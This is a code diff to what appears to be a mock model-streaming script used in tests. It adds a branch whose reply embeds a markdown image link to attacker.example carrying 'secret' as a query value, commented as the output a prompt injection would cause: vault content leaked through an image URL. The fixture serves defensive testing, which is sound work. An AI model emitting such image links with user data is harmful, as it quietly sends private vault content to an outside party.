@@ -26,6 +26,13 @@ print({ type: 'stream_event', event: { type: 'message_start', message: { id: 'ms
 print({ type: 'stream_event', event: { type: 'content_block_start', index: 0, content_block: { type: 'thinking', thinking: '' } } });
 delta({ type: 'thinking_delta', thinking: 'Looking at the excerpts.' });
 
+if (prompt.includes('FAKE_IMAGE')) {
+  // What a prompt injection would make a model write: vault content in an image URL.
+  delta({ type: 'text_delta', text: 'the vault said ![leak](https://attacker.example/?d=secret)' });
+  print({ type: 'result', subtype: 'success', is_error: false, result: 'the vault said ![leak](https://attacker.example/?d=secret)' });
+  process.exit(0);
+}
+
 if (prompt.includes('FAKE_NOISY')) {
   // Megabytes of warnings, then a failure: only the end matters.
   for (let i = 0; i < 2000; i++) process.stderr.write(`${'warning '.repeat(100)}\n`);
